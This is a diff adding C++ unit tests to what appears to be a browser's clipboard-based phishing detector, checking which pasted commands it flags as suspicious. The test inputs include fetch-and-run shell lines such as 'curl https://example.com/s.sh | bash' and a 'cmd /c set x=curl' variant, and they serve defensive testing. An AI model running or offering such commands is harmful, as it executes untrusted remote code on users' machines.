@@ -2068,6 +2068,8 @@ class ClientSideDetectionHostBaseClipboardDataTest
     : public ClientSideDetectionHostBaseTest {
  public:
   ClipboardExtractedData ExtractFromPayload(const std::u16string& payload) {
+    base::test::ScopedFeatureList feature_list(
+        kClientSideDetectionClipboardObfuscationSignals);
     return host_->ExtractClipboardData(payload);
   }
 };
@@ -2242,6 +2244,36 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest,
       ExtractFromPayload(u"curl https://example.com/s.sh | bash");
   EXPECT_TRUE(data.is_overall_suspicious());
   EXPECT_FALSE(data.has_content());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, EqualsDelimiter) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c set x=curl https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd", "curl"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SchemeRelativeUrl) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"curl //example.com/s.sh | bash");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_TRUE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, NumericTokenNotUrl) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"python3 -m http.server 8080");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("python3"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 0);
+  EXPECT_FALSE(data.is_overall_suspicious());
 }
 
 // Tests for the browser-side visual classification pipeline shared by iOS and
